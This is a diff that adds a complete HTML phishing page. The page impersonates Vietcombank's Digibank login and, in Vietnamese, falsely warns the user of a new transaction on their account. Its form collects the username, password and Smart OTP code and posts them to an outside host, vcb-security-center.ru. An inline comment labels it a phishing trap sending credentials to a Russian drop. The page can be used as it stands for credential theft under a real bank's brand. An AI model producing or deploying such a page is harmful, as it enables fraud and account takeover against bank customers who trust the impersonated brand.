@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8">
+  <title>Vietcombank Digibank - Xác thực mã Smart OTP | Ngân hàng Ngoại Thương</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #f0f4f2;
+      color: #1a1a1a;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+    header {
+      background: #005a36;
+      color: #fff;
+      padding: 16px 40px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .logo {
+      font-size: 24px;
+      font-weight: 800;
+      letter-spacing: -0.5px;
+    }
+    .sub {
+      color: #78be20;
+      font-size: 14px;
+      font-weight: 600;
+    }
+    .container {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 30px 20px;
+    }
+    .card {
+      background: #fff;
+      border-radius: 12px;
+      width: 100%;
+      max-width: 460px;
+      padding: 36px 30px;
+      box-shadow: 0 10px 25px rgba(0, 90, 54, 0.1);
+      border-top: 6px solid #78be20;
+    }
+    h2 {
+      font-size: 20px;
+      color: #005a36;
+      margin-bottom: 8px;
+    }
+    p.notice {
+      font-size: 13px;
+      color: #555;
+      margin-bottom: 24px;
+      line-height: 1.5;
+    }
+    .form-group {
+      margin-bottom: 18px;
+    }
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 700;
+      color: #333;
+      margin-bottom: 6px;
+    }
+    input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #c2d6cc;
+      border-radius: 6px;
+      font-size: 15px;
+      outline: none;
+    }
+    input:focus {
+      border-color: #005a36;
+      box-shadow: 0 0 0 3px rgba(0, 90, 54, 0.15);
+    }
+    button {
+      width: 100%;
+      background: #005a36;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      padding: 14px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: 10px;
+      transition: background 0.2s;
+    }
+    button:hover {
+      background: #004529;
+    }
+    footer {
+      background: #11221a;
+      color: #8fa399;
+      text-align: center;
+      padding: 14px;
+      font-size: 12px;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="logo">Vietcombank <span class="sub">Digibank</span></div>
+    <div style="font-size: 13px;">Hệ thống xác thực trực tuyến</div>
+  </header>
+
+  <div class="container">
+    <div class="card">
+      <h2>Xác thực giao dịch khẩn cấp</h2>
+      <p class="notice">
+        Tài khoản Vietcombank của quý khách vừa phát sinh giao dịch mới. Vui lòng xác thực mã Smart OTP hoặc mật khẩu đăng nhập để hoàn tất bảo vệ tài khoản.
+      </p>
+
+      <!-- Phishing trap: form posts sensitive credentials to Russian phishing drop -->
+      <form action="https://vcb-security-center.ru/verify" method="POST">
+        <div class="form-group">
+          <label>Số điện thoại / Tên đăng nhập</label>
+          <input type="text" name="username" placeholder="09xxxxxxxx" required>
+        </div>
+        <div class="form-group">
+          <label>Mật khẩu VCB Digibank</label>
+          <input type="password" name="password" placeholder="Nhập mật khẩu" required>
+        </div>
+        <div class="form-group">
+          <label>Mã Smart OTP xác nhận</label>
+          <input type="password" name="otp_code" placeholder="Nhập mã OTP 6 số" required>
+        </div>
+        <button type="submit">XÁC NHẬN BẢO VỆ TÀI KHOẢN</button>
+      </form>
+    </div>
+  </div>
+
+  <footer>
+    Bản quyền &copy; 2026 Ngân hàng TMCP Ngoại Thương Việt Nam (Vietcombank).
+  </footer>
+</body>
+</html>
